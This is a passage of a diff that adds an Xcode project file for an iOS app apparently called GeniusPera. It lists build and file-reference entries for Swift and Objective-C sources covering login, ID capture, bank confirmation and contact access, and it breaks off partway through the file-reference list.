@@ -1,0 +1,1085 @@
+// !$*UTF8*$!
+{
+	archiveVersion = 1;
+	classes = {
+	};
+	objectVersion = 63;
+	objects = {
+
+/* Begin PBXBuildFile section */
+		1AFF86005E8B4771B7634D6E /* README.md */ = {isa = PBXBuildFile; fileRef = 8AE17522A97D4DAAB3634D6E; };
+		7D14FEDE2E1A77B200F02EA4 /* HighEmptView.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7D14FEDD2E1A77B200F02EA4 /* HighEmptView.swift */; };
+		7D1EC8042E1CB576002739E3 /* HighComModel.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7D1EC8032E1CB576002739E3 /* HighComModel.swift */; };
+		7D1EC8062E1CBA3D002739E3 /* HighDetailViewModel.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7D1EC8052E1CBA3D002739E3 /* HighDetailViewModel.swift */; };
+		7D1EC8082E1CBA4F002739E3 /* HighDetailModel.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7D1EC8072E1CBA4F002739E3 /* HighDetailModel.swift */; };
+		7D1EC80D2E1D02A3002739E3 /* HighIdenViewModel.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7D1EC80C2E1D02A3002739E3 /* HighIdenViewModel.swift */; };
+		7D1EC80F2E1D07BD002739E3 /* HighIdenImageModel.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7D1EC80E2E1D07BD002739E3 /* HighIdenImageModel.swift */; };
+		7D1EC8122E1D0942002739E3 /* HighZipImage.m in Sources */ = {isa = PBXBuildFile; fileRef = 7D1EC8112E1D0942002739E3 /* HighZipImage.m */; };
+		7D1EC8142E1D0CFC002739E3 /* HighApperaViewModel.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7D1EC8132E1D0CFC002739E3 /* HighApperaViewModel.swift */; };
+		7D1EC8162E1D0D36002739E3 /* HighApperaModel.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7D1EC8152E1D0D36002739E3 /* HighApperaModel.swift */; };
+		7D1EC8182E1D1348002739E3 /* HighPeraDataTool.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7D1EC8172E1D1348002739E3 /* HighPeraDataTool.swift */; };
+		7D1EC8CD2E1D56E2002739E3 /* SwiftUIPullToRefresh.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7D1EC8CC2E1D56E2002739E3 /* SwiftUIPullToRefresh.swift */; };
+		7D1EC8D02E1E00A7002739E3 /* GeniusKeyDeviceData+Data.m in Sources */ = {isa = PBXBuildFile; fileRef = 7D1EC8CF2E1E00A7002739E3 /* GeniusKeyDeviceData+Data.m */; };
+		7D1EC8D32E1E00FF002739E3 /* GeniusKeyDeviceData+NToo.m in Sources */ = {isa = PBXBuildFile; fileRef = 7D1EC8D22E1E00FF002739E3 /* GeniusKeyDeviceData+NToo.m */; };
+		7D3454762E08E4FD004968B3 /* HightNetWorkTool.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7D3454752E08E4FD004968B3 /* HightNetWorkTool.swift */; };
+		7D3454782E08E78D004968B3 /* HightResPonse.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7D3454772E08E78D004968B3 /* HightResPonse.swift */; };
+		7D34547B2E08F950004968B3 /* HighRequestPath.m in Sources */ = {isa = PBXBuildFile; fileRef = 7D34547A2E08F950004968B3 /* HighRequestPath.m */; };
+		7D34547D2E08FBAB004968B3 /* HighLauchModel.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7D34547C2E08FBAB004968B3 /* HighLauchModel.swift */; };
+		7D3454802E09051F004968B3 /* HighPageController.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7D34547F2E09051F004968B3 /* HighPageController.swift */; };
+		7D3454822E09054E004968B3 /* HighPageView.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7D3454812E09054E004968B3 /* HighPageView.swift */; };
+		7D3454842E093B30004968B3 /* HCycleHorseView.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7D3454832E093B30004968B3 /* HCycleHorseView.swift */; };
+		7D3454862E093F07004968B3 /* HHorseLoopView.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7D3454852E093F07004968B3 /* HHorseLoopView.swift */; };
+		7D3536482DBFAC8200C9CFA0 /* GeniusAppyTopMsgView.m in Sources */ = {isa = PBXBuildFile; fileRef = 7D3536472DBFAC8200C9CFA0 /* GeniusAppyTopMsgView.m */; };
+		7D35364B2DBFAD8000C9CFA0 /* GeniusIdnetiView.m in Sources */ = {isa = PBXBuildFile; fileRef = 7D35364A2DBFAD8000C9CFA0 /* GeniusIdnetiView.m */; };
+		7D35364D2DBFAD8900C9CFA0 /* GeniusIdnetiView.xib in Resources */ = {isa = PBXBuildFile; fileRef = 7D35364C2DBFAD8900C9CFA0 /* GeniusIdnetiView.xib */; };
+		7D35364F2DBFB30300C9CFA0 /* GeniusApplyGuideView.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7D35364E2DBFB30300C9CFA0 /* GeniusApplyGuideView.swift */; };
+		7D3536522DBFB6E900C9CFA0 /* GeniusIdnetiTypesController.m in Sources */ = {isa = PBXBuildFile; fileRef = 7D3536512DBFB6E900C9CFA0 /* GeniusIdnetiTypesController.m */; };
+		7D3536552DBFB86D00C9CFA0 /* GeniusIdnetiTypesView.m in Sources */ = {isa = PBXBuildFile; fileRef = 7D3536542DBFB86D00C9CFA0 /* GeniusIdnetiTypesView.m */; };
+		7D35365B2DBFC59900C9CFA0 /* GeniusIdenViewController+ImagePicker.m in Sources */ = {isa = PBXBuildFile; fileRef = 7D35365A2DBFC59900C9CFA0 /* GeniusIdenViewController+ImagePicker.m */; };
+		7D3536602DC06D4800C9CFA0 /* GeniusIdentiFixView.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7D35365F2DC06D4800C9CFA0 /* GeniusIdentiFixView.swift */; };
+		7D35366B2DC0771200C9CFA0 /* GeniusCommonInput.m in Sources */ = {isa = PBXBuildFile; fileRef = 7D35366A2DC0771200C9CFA0 /* GeniusCommonInput.m */; };
+		7D35366D2DC0771800C9CFA0 /* GeniusCommonInput.xib in Resources */ = {isa = PBXBuildFile; fileRef = 7D35366C2DC0771800C9CFA0 /* GeniusCommonInput.xib */; };
+		7D35366F2DC07DF600C9CFA0 /* GeniusDatePickerView.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7D35366E2DC07DF600C9CFA0 /* GeniusDatePickerView.swift */; };
+		7D5292742DC0AE99003E07DC /* GeniusApplyController.m in Sources */ = {isa = PBXBuildFile; fileRef = 7D5292732DC0AE99003E07DC /* GeniusApplyController.m */; };
+		7D5292792DC0BA12003E07DC /* GeniusEnumPickerView.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7D5292782DC0BA12003E07DC /* GeniusEnumPickerView.swift */; };
+		7D52927E2DC0BDFD003E07DC /* GeniusAddrTool.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7D52927D2DC0BDFD003E07DC /* GeniusAddrTool.swift */; };
+		7D5292862DC0C0E6003E07DC /* GeniusAddrsPickerView.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7D5292852DC0C0E6003E07DC /* GeniusAddrsPickerView.swift */; };
+		7D52928C2DC1145D003E07DC /* GeniusContactController.m in Sources */ = {isa = PBXBuildFile; fileRef = 7D52928B2DC1145D003E07DC /* GeniusContactController.m */; };
+		7D64C4732DD392E100865030 /* GeniusWebUrlTool.m in Sources */ = {isa = PBXBuildFile; fileRef = 7D64C4722DD392E100865030 /* GeniusWebUrlTool.m */; };
+		7D6B2EDE2DBF607E003AAF94 /* GeniusDetailBillHeader.m in Sources */ = {isa = PBXBuildFile; fileRef = 7D6B2EDD2DBF607E003AAF94 /* GeniusDetailBillHeader.m */; };
+		7D6B2EE32DBF6A01003AAF94 /* GeniusIdenViewController.m in Sources */ = {isa = PBXBuildFile; fileRef = 7D6B2EE12DBF6A01003AAF94 /* GeniusIdenViewController.m */; };
+		7D6B2EE42DBF6A01003AAF94 /* GeniusIdenViewController.xib in Resources */ = {isa = PBXBuildFile; fileRef = 7D6B2EE22DBF6A01003AAF94 /* GeniusIdenViewController.xib */; };
+		7D7FDFAF2DB6284C00D80B1D /* Assets.xcassets in Resources */ = {isa = PBXBuildFile; fileRef = 7D7FDFA32DB6284C00D80B1D /* Assets.xcassets */; };
+		7D7FDFB12DB6284C00D80B1D /* LaunchScreen.storyboard in Resources */ = {isa = PBXBuildFile; fileRef = 7D7FDFA62DB6284C00D80B1D /* LaunchScreen.storyboard */; };
+		7D7FDFB22DB6284C00D80B1D /* Main.storyboard in Resources */ = {isa = PBXBuildFile; fileRef = 7D7FDFA92DB6284C00D80B1D /* Main.storyboard */; };
+		7D7FDFB32DB6284C00D80B1D /* AppDelegate.m in Sources */ = {isa = PBXBuildFile; fileRef = 7D7FDFA22DB6284C00D80B1D /* AppDelegate.m */; };
+		7D7FDFB42DB6284C00D80B1D /* main.m in Sources */ = {isa = PBXBuildFile; fileRef = 7D7FDFA72DB6284C00D80B1D /* main.m */; };
+		7D7FDFB62DB6284C00D80B1D /* ViewController.m in Sources */ = {isa = PBXBuildFile; fileRef = 7D7FDFAD2DB6284C00D80B1D /* ViewController.m */; };
+		7D7FDFB92DB62A0D00D80B1D /* GenStarConfig.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7D7FDFB82DB62A0D00D80B1D /* GenStarConfig.swift */; };
+		7D7FDFBD2DB62C4B00D80B1D /* GeniusTool.m in Sources */ = {isa = PBXBuildFile; fileRef = 7D7FDFBC2DB62C4B00D80B1D /* GeniusTool.m */; };
+		7D7FDFC02DB62F0600D80B1D /* JHSysAlertUtil.m in Sources */ = {isa = PBXBuildFile; fileRef = 7D7FDFBF2DB62F0600D80B1D /* JHSysAlertUtil.m */; };
+		7D7FDFEC2DB62F9600D80B1D /* BaseTableViewDataSource.m in Sources */ = {isa = PBXBuildFile; fileRef = 7D7FDFC62DB62F9600D80B1D /* BaseTableViewDataSource.m */; };
+		7D7FDFED2DB62F9600D80B1D /* ViewHelper.m in Sources */ = {isa = PBXBuildFile; fileRef = 7D7FDFEA2DB62F9600D80B1D /* ViewHelper.m */; };
+		7D7FDFEE2DB62F9600D80B1D /* ComColorManager.m in Sources */ = {isa = PBXBuildFile; fileRef = 7D7FDFE82DB62F9600D80B1D /* ComColorManager.m */; };
+		7D7FDFF12DB62F9600D80B1D /* AppCommon.m in Sources */ = {isa = PBXBuildFile; fileRef = 7D7FDFE62DB62F9600D80B1D /* AppCommon.m */; };
+		7D7FDFF32DB62F9600D80B1D /* AppNavigationController.m in Sources */ = {isa = PBXBuildFile; fileRef = 7D7FDFCB2DB62F9600D80B1D /* AppNavigationController.m */; };
+		7D7FDFF52DB62F9600D80B1D /* BaseViewController.m in Sources */ = {isa = PBXBuildFile; fileRef = 7D7FDFCF2DB62F9600D80B1D /* BaseViewController.m */; };
+		7D7FDFF72DB62F9600D80B1D /* BaseTableView.m in Sources */ = {isa = PBXBuildFile; fileRef = 7D7FDFC22DB62F9600D80B1D /* BaseTableView.m */; };
+		7D7FDFF82DB62F9600D80B1D /* BaseTableViewDelegate.m in Sources */ = {isa = PBXBuildFile; fileRef = 7D7FDFC82DB62F9600D80B1D /* BaseTableViewDelegate.m */; };
+		7D7FDFF92DB62F9600D80B1D /* AppTabBarController.m in Sources */ = {isa = PBXBuildFile; fileRef = 7D7FDFCD2DB62F9600D80B1D /* AppTabBarController.m */; };
+		7D7FDFFA2DB62F9600D80B1D /* BaseTableViewCell.m in Sources */ = {isa = PBXBuildFile; fileRef = 7D7FDFC42DB62F9600D80B1D /* BaseTableViewCell.m */; };
+		7D7FE0042DB630AE00D80B1D /* NSObject+Additions.m in Sources */ = {isa = PBXBuildFile; fileRef = 7D7FE0002DB630AE00D80B1D /* NSObject+Additions.m */; };
+		7D7FE0062DB630AE00D80B1D /* UIView+Additions.m in Sources */ = {isa = PBXBuildFile; fileRef = 7D7FE0022DB630AE00D80B1D /* UIView+Additions.m */; };
+		7D7FE2C32DB72FEB00D80B1D /* GeniusGuideView.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7D7FE2C22DB72FEB00D80B1D /* GeniusGuideView.swift */; };
+		7D7FE2C52DB7330800D80B1D /* GeniusLaunchPage.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7D7FE2C42DB7330800D80B1D /* GeniusLaunchPage.swift */; };
+		7D7FE2C72DB7363800D80B1D /* GeniusUITool.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7D7FE2C62DB7363800D80B1D /* GeniusUITool.swift */; };
+		7DCE212B2E1A74DB00514DD5 /* HighUtcListModel.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7DCE212A2E1A74DB00514DD5 /* HighUtcListModel.swift */; };
+		7DD513E52DC30DD100DF8330 /* GeniusContactAuthTool.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7DD513E42DC30DD100DF8330 /* GeniusContactAuthTool.swift */; };
+		7DD513E72DC313A000DF8330 /* GeniusBankConrimView.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7DD513E62DC313A000DF8330 /* GeniusBankConrimView.swift */; };
+		7DD513F02DC31FBB00DF8330 /* GeniusWebController.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7DD513EF2DC31FBB00DF8330 /* GeniusWebController.swift */; };
+		7DD513F22DC3211400DF8330 /* GeniusJSOperation.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7DD513F12DC3211400DF8330 /* GeniusJSOperation.swift */; };
+		7DD513F42DC36B3000DF8330 /* GeniusAddressData.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7DD513F32DC36B3000DF8330 /* GeniusAddressData.swift */; };
+		7DD516482DC3757400DF8330 /* GeniusTrackingTool.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7DD516472DC3757400DF8330 /* GeniusTrackingTool.swift */; };
+		7DD5164B2DC375CA00DF8330 /* GeniusKeyChain.m in Sources */ = {isa = PBXBuildFile; fileRef = 7DD5164A2DC375CA00DF8330 /* GeniusKeyChain.m */; };
+		7DD5164E2DC3A1F400DF8330 /* GeniusKeyDeviceData.m in Sources */ = {isa = PBXBuildFile; fileRef = 7DD5164D2DC3A1F400DF8330 /* GeniusKeyDeviceData.m */; };
+		7DF349E52DB8CD240007C1C3 /* GeniusMenuBarView.m in Sources */ = {isa = PBXBuildFile; fileRef = 7DF349E42DB8CD240007C1C3 /* GeniusMenuBarView.m */; };
+		7DF349E72DB8CD2A0007C1C3 /* GeniusMenuBarView.xib in Resources */ = {isa = PBXBuildFile; fileRef = 7DF349E62DB8CD2A0007C1C3 /* GeniusMenuBarView.xib */; };
+		7DF349EF2DB9D9140007C1C3 /* GeniusLoginViewController.xib in Resources */ = {isa = PBXBuildFile; fileRef = 7DF349EE2DB9D9140007C1C3 /* GeniusLoginViewController.xib */; };
+		7DF349F02DB9D9140007C1C3 /* GeniusLoginViewController.m in Sources */ = {isa = PBXBuildFile; fileRef = 7DF349ED2DB9D9140007C1C3 /* GeniusLoginViewController.m */; };
+		7DF349F32DB9DBDD0007C1C3 /* GeniusLoginView.m in Sources */ = {isa = PBXBuildFile; fileRef = 7DF349F22DB9DBDD0007C1C3 /* GeniusLoginView.m */; };
+		7DF349F52DB9DBE60007C1C3 /* GeniusLoginView.xib in Resources */ = {isa = PBXBuildFile; fileRef = 7DF349F42DB9DBE60007C1C3 /* GeniusLoginView.xib */; };
+		7DF349FC2DBA3B2E0007C1C3 /* GeniusDetailViewController.m in Sources */ = {isa = PBXBuildFile; fileRef = 7DF349FB2DBA3B2E0007C1C3 /* GeniusDetailViewController.m */; };
+		7DF349FF2DBA3D290007C1C3 /* GeniusDetailTableViewCell.m in Sources */ = {isa = PBXBuildFile; fileRef = 7DF349FE2DBA3D290007C1C3 /* GeniusDetailTableViewCell.m */; };
+		7DF34A082DBB16500007C1C3 /* GeniusOrderTableViewCell.m in Sources */ = {isa = PBXBuildFile; fileRef = 7DF34A072DBB16500007C1C3 /* GeniusOrderTableViewCell.m */; };
+		7DFB84832E094ED6006C9A42 /* Color+High.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7DFB84822E094ED6006C9A42 /* Color+High.swift */; };
+		7DFB84852E099710006C9A42 /* HighMainModel.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7DFB84842E099710006C9A42 /* HighMainModel.swift */; };
+		7DFB84872E099DC6006C9A42 /* HighPerInViewModel.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7DFB84862E099DC6006C9A42 /* HighPerInViewModel.swift */; };
+		7DFB84892E099E17006C9A42 /* HighPerInModel.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7DFB84882E099E17006C9A42 /* HighPerInModel.swift */; };
+		7DFB848F2E09A00D006C9A42 /* HighToastMsg.m in Sources */ = {isa = PBXBuildFile; fileRef = 7DFB848E2E09A00D006C9A42 /* HighToastMsg.m */; };
+		7DFBFB3E2E1A0965004F1922 /* HighMiController.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7DFBFB3D2E1A0965004F1922 /* HighMiController.swift */; };
+		7DFBFB402E1A0973004F1922 /* HighMiView.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7DFBFB3F2E1A0973004F1922 /* HighMiView.swift */; };
+		7DFBFB422E1A0BF8004F1922 /* HighMiModel.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7DFBFB412E1A0BF8004F1922 /* HighMiModel.swift */; };
+		7DFBFB442E1A527D004F1922 /* HighSetController.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7DFBFB432E1A527D004F1922 /* HighSetController.swift */; };
+		7DFBFB462E1A528C004F1922 /* HightSetView.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7DFBFB452E1A528C004F1922 /* HightSetView.swift */; };
+		7DFBFB482E1A5954004F1922 /* HighGoOutController.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7DFBFB472E1A5954004F1922 /* HighGoOutController.swift */; };
+		7DFBFB4A2E1A595E004F1922 /* HighGoOutView.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7DFBFB492E1A595E004F1922 /* HighGoOutView.swift */; };
+		7DFBFB4C2E1A5E8E004F1922 /* HighBaseModel.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7DFBFB4B2E1A5E8E004F1922 /* HighBaseModel.swift */; };
+		7DFBFB4E2E1A61D3004F1922 /* HighDelAccController.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7DFBFB4D2E1A61D3004F1922 /* HighDelAccController.swift */; };
+		7DFBFB502E1A61DC004F1922 /* HighDelAccView.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7DFBFB4F2E1A61DC004F1922 /* HighDelAccView.swift */; };
+		7DFBFB522E1A6538004F1922 /* GeniusAlertController.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7DFBFB512E1A6538004F1922 /* GeniusAlertController.swift */; };
+		7DFBFB542E1A66E3004F1922 /* HighOrderController.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7DFBFB532E1A66E3004F1922 /* HighOrderController.swift */; };
+		C6964413DC00D433569A1EA2 /* Pods_GeniusPera.framework in Frameworks */ = {isa = PBXBuildFile; fileRef = 274BB6CED21236387AFA43E2 /* Pods_GeniusPera.framework */; };
+/* End PBXBuildFile section */
+
+/* Begin PBXFileReference section */
+		8AE17522A97D4DAAB3634D6E /* README.md */ = {isa = PBXFileReference; lastKnownFileType = net.daringfireball.markdown; path = README.md; sourceTree = "<group>"; };
+		274BB6CED21236387AFA43E2 /* Pods_GeniusPera.framework */ = {isa = PBXFileReference; explicitFileType = wrapper.framework; includeInIndex = 0; path = Pods_GeniusPera.framework; sourceTree = BUILT_PRODUCTS_DIR; };
+		36C67AC2B14B1343D3E2C525 /* Pods-GeniusPera.release.xcconfig */ = {isa = PBXFileReference; includeInIndex = 1; lastKnownFileType = text.xcconfig; name = "Pods-GeniusPera.release.xcconfig"; path = "Target Support Files/Pods-GeniusPera/Pods-GeniusPera.release.xcconfig"; sourceTree = "<group>"; };
+		66B1504B3AF2E09A718F6C28 /* Pods-GeniusPera.debug.xcconfig */ = {isa = PBXFileReference; includeInIndex = 1; lastKnownFileType = text.xcconfig; name = "Pods-GeniusPera.debug.xcconfig"; path = "Target Support Files/Pods-GeniusPera/Pods-GeniusPera.debug.xcconfig"; sourceTree = "<group>"; };
+		7D14FEDD2E1A77B200F02EA4 /* HighEmptView.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = HighEmptView.swift; sourceTree = "<group>"; };
+		7D1EC8032E1CB576002739E3 /* HighComModel.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = HighComModel.swift; sourceTree = "<group>"; };
+		7D1EC8052E1CBA3D002739E3 /* HighDetailViewModel.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = HighDetailViewModel.swift; sourceTree = "<group>"; };
+		7D1EC8072E1CBA4F002739E3 /* HighDetailModel.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = HighDetailModel.swift; sourceTree = "<group>"; };
+		7D1EC80C2E1D02A3002739E3 /* HighIdenViewModel.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = HighIdenViewModel.swift; sourceTree = "<group>"; };
+		7D1EC80E2E1D07BD002739E3 /* HighIdenImageModel.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = HighIdenImageModel.swift; sourceTree = "<group>"; };
+		7D1EC8102E1D0942002739E3 /* HighZipImage.h */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.c.h; path = HighZipImage.h; sourceTree = "<group>"; };
+		7D1EC8112E1D0942002739E3 /* HighZipImage.m */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.c.objc; path = HighZipImage.m; sourceTree = "<group>"; };
+		7D1EC8132E1D0CFC002739E3 /* HighApperaViewModel.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = HighApperaViewModel.swift; sourceTree = "<group>"; };
+		7D1EC8152E1D0D36002739E3 /* HighApperaModel.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = HighApperaModel.swift; sourceTree = "<group>"; };
+		7D1EC8172E1D1348002739E3 /* HighPeraDataTool.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = HighPeraDataTool.swift; sourceTree = "<group>"; };
+		7D1EC8CC2E1D56E2002739E3 /* SwiftUIPullToRefresh.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = SwiftUIPullToRefresh.swift; sourceTree = "<group>"; };
+		7D1EC8CE2E1E00A7002739E3 /* GeniusKeyDeviceData+Data.h */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.c.h; path = "GeniusKeyDeviceData+Data.h"; sourceTree = "<group>"; };
+		7D1EC8CF2E1E00A7002739E3 /* GeniusKeyDeviceData+Data.m */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.c.objc; path = "GeniusKeyDeviceData+Data.m"; sourceTree = "<group>"; };
+		7D1EC8D12E1E00FF002739E3 /* GeniusKeyDeviceData+NToo.h */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.c.h; path = "GeniusKeyDeviceData+NToo.h"; sourceTree = "<group>"; };
+		7D1EC8D22E1E00FF002739E3 /* GeniusKeyDeviceData+NToo.m */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.c.objc; path = "GeniusKeyDeviceData+NToo.m"; sourceTree = "<group>"; };
+		7D3454752E08E4FD004968B3 /* HightNetWorkTool.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = HightNetWorkTool.swift; sourceTree = "<group>"; };
+		7D3454772E08E78D004968B3 /* HightResPonse.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = HightResPonse.swift; sourceTree = "<group>"; };
+		7D3454792E08F950004968B3 /* HighRequestPath.h */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.c.h; path = HighRequestPath.h; sourceTree = "<group>"; };
+		7D34547A2E08F950004968B3 /* HighRequestPath.m */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.c.objc; path = HighRequestPath.m; sourceTree = "<group>"; };
+		7D34547C2E08FBAB004968B3 /* HighLauchModel.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = HighLauchModel.swift; sourceTree = "<group>"; };
+		7D34547F2E09051F004968B3 /* HighPageController.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = HighPageController.swift; sourceTree = "<group>"; };
+		7D3454812E09054E004968B3 /* HighPageView.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = HighPageView.swift; sourceTree = "<group>"; };
+		7D3454832E093B30004968B3 /* HCycleHorseView.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = HCycleHorseView.swift; sourceTree = "<group>"; };
+		7D3454852E093F07004968B3 /* HHorseLoopView.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = HHorseLoopView.swift; sourceTree = "<group>"; };
+		7D3536462DBFAC8200C9CFA0 /* GeniusAppyTopMsgView.h */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.c.h; path = GeniusAppyTopMsgView.h; sourceTree = "<group>"; };
+		7D3536472DBFAC8200C9CFA0 /* GeniusAppyTopMsgView.m */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.c.objc; path = GeniusAppyTopMsgView.m; sourceTree = "<group>"; };
+		7D3536492DBFAD8000C9CFA0 /* GeniusIdnetiView.h */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.c.h; path = GeniusIdnetiView.h; sourceTree = "<group>"; };
+		7D35364A2DBFAD8000C9CFA0 /* GeniusIdnetiView.m */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.c.objc; path = GeniusIdnetiView.m; sourceTree = "<group>"; };
+		7D35364C2DBFAD8900C9CFA0 /* GeniusIdnetiView.xib */ = {isa = PBXFileReference; lastKnownFileType = file.xib; path = GeniusIdnetiView.xib; sourceTree = "<group>"; };
+		7D35364E2DBFB30300C9CFA0 /* GeniusApplyGuideView.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = GeniusApplyGuideView.swift; sourceTree = "<group>"; };
+		7D3536502DBFB6E900C9CFA0 /* GeniusIdnetiTypesController.h */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.c.h; path = GeniusIdnetiTypesController.h; sourceTree = "<group>"; };
+		7D3536512DBFB6E900C9CFA0 /* GeniusIdnetiTypesController.m */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.c.objc; path = GeniusIdnetiTypesController.m; sourceTree = "<group>"; };
+		7D3536532DBFB86D00C9CFA0 /* GeniusIdnetiTypesView.h */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.c.h; path = GeniusIdnetiTypesView.h; sourceTree = "<group>"; };
+		7D3536542DBFB86D00C9CFA0 /* GeniusIdnetiTypesView.m */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.c.objc; path = GeniusIdnetiTypesView.m; sourceTree = "<group>"; };
+		7D3536592DBFC59900C9CFA0 /* GeniusIdenViewController+ImagePicker.h */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.c.h; path = "GeniusIdenViewController+ImagePicker.h"; sourceTree = "<group>"; };
+		7D35365A2DBFC59900C9CFA0 /* GeniusIdenViewController+ImagePicker.m */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.c.objc; path = "GeniusIdenViewController+ImagePicker.m"; sourceTree = "<group>"; };
+		7D35365F2DC06D4800C9CFA0 /* GeniusIdentiFixView.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = GeniusIdentiFixView.swift; sourceTree = "<group>"; };
+		7D3536692DC0771200C9CFA0 /* GeniusCommonInput.h */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.c.h; path = GeniusCommonInput.h; sourceTree = "<group>"; };
+		7D35366A2DC0771200C9CFA0 /* GeniusCommonInput.m */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.c.objc; path = GeniusCommonInput.m; sourceTree = "<group>"; };
+		7D35366C2DC0771800C9CFA0 /* GeniusCommonInput.xib */ = {isa = PBXFileReference; lastKnownFileType = file.xib; path = GeniusCommonInput.xib; sourceTree = "<group>"; };
+		7D35366E2DC07DF600C9CFA0 /* GeniusDatePickerView.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = GeniusDatePickerView.swift; sourceTree = "<group>"; };
+		7D5292722DC0AE99003E07DC /* GeniusApplyController.h */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.c.h; path = GeniusApplyController.h; sourceTree = "<group>"; };
+		7D5292732DC0AE99003E07DC /* GeniusApplyController.m */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.c.objc; path = GeniusApplyController.m; sourceTree = "<group>"; };
+		7D5292782DC0BA12003E07DC /* GeniusEnumPickerView.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = GeniusEnumPickerView.swift; sourceTree = "<group>"; };
+		7D52927D2DC0BDFD003E07DC /* GeniusAddrTool.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = GeniusAddrTool.swift; sourceTree = "<group>"; };
+		7D5292852DC0C0E6003E07DC /* GeniusAddrsPickerView.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = GeniusAddrsPickerView.swift; sourceTree = "<group>"; };
+		7D52928A2DC1145D003E07DC /* GeniusContactController.h */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.c.h; path = GeniusContactController.h; sourceTree = "<group>"; };
